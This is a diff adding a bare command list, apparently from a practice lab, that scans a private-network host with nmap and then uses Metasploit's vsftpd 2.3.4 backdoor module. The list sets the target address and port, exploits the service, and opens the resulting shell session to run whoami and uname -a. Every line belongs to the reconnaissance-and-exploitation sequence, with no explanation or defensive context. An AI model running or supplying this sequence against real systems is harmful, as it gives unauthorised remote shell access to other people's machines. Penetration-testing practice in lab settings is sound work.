@@ -1,0 +1,17 @@
+ifconfig
+ping -c 4 192.168.56.102
+nmap -sV -p 21 192.168.56.102
+msfconsole
+search vsftpd
+use exploit/unix/ftp/vsftpd_234_backdoor
+show options
+set RHOSTS 192.168.56.102
+set RPORT 21
+show options
+check
+exploit
+sessions
+sessions -i 1
+whoami
+uname -a
+exit
